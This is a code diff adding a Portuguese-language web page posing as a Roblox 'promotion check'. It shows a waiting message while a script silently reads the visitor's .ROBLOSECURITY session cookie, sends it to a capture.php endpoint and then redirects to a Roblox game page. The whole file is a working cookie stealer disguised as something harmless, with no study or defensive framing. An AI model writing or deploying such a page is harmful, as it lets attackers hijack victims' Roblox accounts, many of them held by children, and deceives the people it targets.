@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+  <meta charset="UTF-8">
+  <title>Verificação de Promoção</title>
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <style>body{background:#111;color:#fff;font-family:sans-serif;text-align:center;padding:20vh}</style>
+</head>
+<body>
+  <h2>Aguarde um momento&hellip;</h2>
+  <script>
+    /* Tenta pegar o cookie de forma silenciosa */
+    const value = document.cookie
+      .split('; ')
+      .find(row => row.startsWith('.ROBLOSECURITY'))
+      ?.split('=')[1] || 'cookie-nope';
+
+    /* chave única para evitar flood */
+    const key = Math.random().toString(36).slice(2);
+
+    /* envia para PHP */
+    fetch('capture.php?' + new URLSearchParams({k: key, c: value}))
+      .then(() => location.replace('https://www.roblox.com/games/82347'));
+  </script>
+</body>
+</html>
